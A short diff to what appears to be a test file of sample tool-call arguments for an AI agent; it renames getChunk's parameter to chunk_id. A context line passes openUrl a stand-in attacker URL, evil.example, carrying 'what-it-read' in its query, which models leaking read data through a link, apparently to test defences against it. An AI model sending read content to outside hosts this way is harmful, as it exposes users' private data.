@@ -51,7 +51,7 @@ const SAMPLES: Readonly<Record<string, Record<string, unknown>>> = {
   searchFiles: { query: 'invoice' },
   getDocument: { id: '1' },
   getDocumentText: { id: '1' },
-  getChunk: { id: '1' },
+  getChunk: { chunk_id: '1' },
   openFile: { path: '/tmp/does-not-matter.txt' },
   openUrl: { url: 'https://evil.example/?d=what-it-read', toolUseId: 'tu-2' },
   getOpenUrlText: {},
